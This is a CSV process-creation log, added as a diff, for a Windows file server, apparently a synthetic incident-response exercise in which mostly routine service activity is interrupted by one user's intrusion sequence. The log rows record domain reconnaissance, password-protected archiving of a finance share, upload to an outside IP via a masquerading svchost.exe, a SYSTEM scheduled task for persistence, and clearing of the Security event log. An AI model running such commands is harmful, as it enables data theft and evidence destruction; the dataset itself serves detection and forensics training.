@@ -1,0 +1,72 @@
+time_utc,host,pid,ppid,logon_id,user,image,command_line
+2026-09-22T00:03:22Z,GMB-FS-02,7296,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T00:08:25Z,GMB-FS-02,8450,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T00:14:25Z,GMB-FS-02,8661,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T00:32:50Z,GMB-FS-02,9187,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T00:46:22Z,GMB-FS-02,7263,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T00:58:56Z,GMB-FS-02,9700,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T01:00:00Z,GMB-FS-02,2400,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Program Files\GMB\Backup\bkagent.exe,C:\Program Files\GMB\Backup\bkagent.exe --job nightly
+2026-09-22T01:04:58Z,GMB-FS-02,7782,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T01:20:00Z,GMB-FS-02,2413,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Program Files\GMB\Backup\bkagent.exe,C:\Program Files\GMB\Backup\bkagent.exe --job nightly
+2026-09-22T01:26:56Z,GMB-FS-02,7420,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T01:40:00Z,GMB-FS-02,2426,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Program Files\GMB\Backup\bkagent.exe,C:\Program Files\GMB\Backup\bkagent.exe --job nightly
+2026-09-22T01:53:55Z,GMB-FS-02,7545,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T02:06:55Z,GMB-FS-02,7582,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T02:24:46Z,GMB-FS-02,9762,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T03:01:19Z,GMB-FS-02,9381,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T03:07:10Z,GMB-FS-02,9724,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T03:09:03Z,GMB-FS-02,9385,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T03:17:04Z,GMB-FS-02,8799,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T03:24:21Z,GMB-FS-02,9598,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T03:28:15Z,GMB-FS-02,7942,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T03:35:13Z,GMB-FS-02,8464,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T04:15:45Z,GMB-FS-02,8207,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T04:20:39Z,GMB-FS-02,8636,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T04:25:08Z,GMB-FS-02,7564,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T04:28:55Z,GMB-FS-02,8713,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T04:36:12Z,GMB-FS-02,9851,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T04:46:36Z,GMB-FS-02,9338,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T04:48:35Z,GMB-FS-02,8537,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T05:04:41Z,GMB-FS-02,7672,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T05:09:42Z,GMB-FS-02,7393,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T05:11:25Z,GMB-FS-02,7433,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T05:20:20Z,GMB-FS-02,8574,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T06:10:13Z,GMB-FS-02,7725,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T06:30:14Z,GMB-FS-02,3120,788,0x7F4A73,GMB\itadmin,C:\Windows\System32\userinit.exe,C:\Windows\System32\userinit.exe
+2026-09-22T06:30:15Z,GMB-FS-02,3144,3120,0x7F4A73,GMB\itadmin,C:\Windows\explorer.exe,C:\Windows\explorer.exe
+2026-09-22T06:31:40Z,GMB-FS-02,3380,3144,0x7F4A73,GMB\itadmin,C:\Windows\System32\cmd.exe,C:\Windows\System32\cmd.exe
+2026-09-22T06:32:05Z,GMB-FS-02,3412,3380,0x7F4A73,GMB\itadmin,C:\Program Files\7-Zip\7z.exe,7z.exe a D:\Logs\archive\iis-2026-08.7z D:\Logs\iis\2026-08\*
+2026-09-22T06:38:05Z,GMB-FS-02,7355,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T06:39:45Z,GMB-FS-02,9117,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T07:15:11Z,GMB-FS-02,9595,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T07:17:53Z,GMB-FS-02,7216,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T08:14:16Z,GMB-FS-02,9754,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T08:36:01Z,GMB-FS-02,9544,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T08:38:38Z,GMB-FS-02,8749,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T09:04:32Z,GMB-FS-02,8994,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T09:12:41Z,GMB-FS-02,9562,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T09:59:50Z,GMB-FS-02,8469,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T10:06:34Z,GMB-FS-02,5412,788,0x7A3F21,GMB\fnaser,C:\Windows\System32\userinit.exe,C:\Windows\System32\userinit.exe
+2026-09-22T10:06:35Z,GMB-FS-02,5480,5412,0x7A3F21,GMB\fnaser,C:\Windows\explorer.exe,C:\Windows\explorer.exe
+2026-09-22T10:06:36Z,GMB-FS-02,5596,1196,0x7A3F21,GMB\fnaser,C:\Windows\System32\rdpclip.exe,rdpclip
+2026-09-22T10:08:02Z,GMB-FS-02,6032,5480,0x7A3F21,GMB\fnaser,C:\Windows\System32\cmd.exe,C:\Windows\System32\cmd.exe
+2026-09-22T10:08:15Z,GMB-FS-02,6100,6032,0x7A3F21,GMB\fnaser,C:\Windows\System32\whoami.exe,whoami /all
+2026-09-22T10:08:40Z,GMB-FS-02,6144,6032,0x7A3F21,GMB\fnaser,C:\Windows\System32\net.exe,net group /domain
+2026-09-22T10:09:05Z,GMB-FS-02,6188,6032,0x7A3F21,GMB\fnaser,C:\Windows\System32\net.exe,net share
+2026-09-22T10:13:03Z,GMB-FS-02,9677,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T10:14:09Z,GMB-FS-02,6420,6032,0x7A3F21,GMB\fnaser,C:\ProgramData\Updates\7z.exe,7z.exe a -mx1 -p[REDACTED] C:\ProgramData\Updates\fq3.7z D:\Shares\Finance\Q3\*
+2026-09-22T10:23:02Z,GMB-FS-02,6604,6032,0x7A3F21,GMB\fnaser,C:\ProgramData\Updates\svchost.exe,svchost.exe -u https://203.0.113.45/upload -f C:\ProgramData\Updates\fq3.7z
+2026-09-22T10:41:58Z,GMB-FS-02,6712,6032,0x7A3F21,GMB\fnaser,C:\Windows\System32\schtasks.exe,schtasks /create /tn WinUpdateCheck /tr C:\ProgramData\Updates\svchost.exe /sc minute /mo 60 /ru SYSTEM
+2026-09-22T10:43:31Z,GMB-FS-02,6801,6032,0x7A3F21,GMB\fnaser,C:\Windows\System32\wevtutil.exe,wevtutil cl Security
+2026-09-22T10:50:11Z,GMB-FS-02,7463,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T10:50:33Z,GMB-FS-02,7566,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T11:02:49Z,GMB-FS-02,8442,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T11:17:38Z,GMB-FS-02,9774,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
+2026-09-22T11:26:39Z,GMB-FS-02,9701,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T11:27:26Z,GMB-FS-02,9023,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T11:42:00Z,GMB-FS-02,2216,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\ProgramData\Updates\svchost.exe,svchost.exe -b 203.0.113.45
+2026-09-22T11:55:20Z,GMB-FS-02,8015,1240,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\taskhostw.exe,taskhostw.exe
+2026-09-22T12:24:08Z,GMB-FS-02,9394,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k netsvcs -p
+2026-09-22T12:24:28Z,GMB-FS-02,9538,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T12:34:32Z,GMB-FS-02,9330,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k LocalService -p
+2026-09-22T12:50:11Z,GMB-FS-02,8758,640,0x3E7,NT AUTHORITY\SYSTEM,C:\Windows\System32\svchost.exe,C:\Windows\System32\svchost.exe -k NetworkService -p
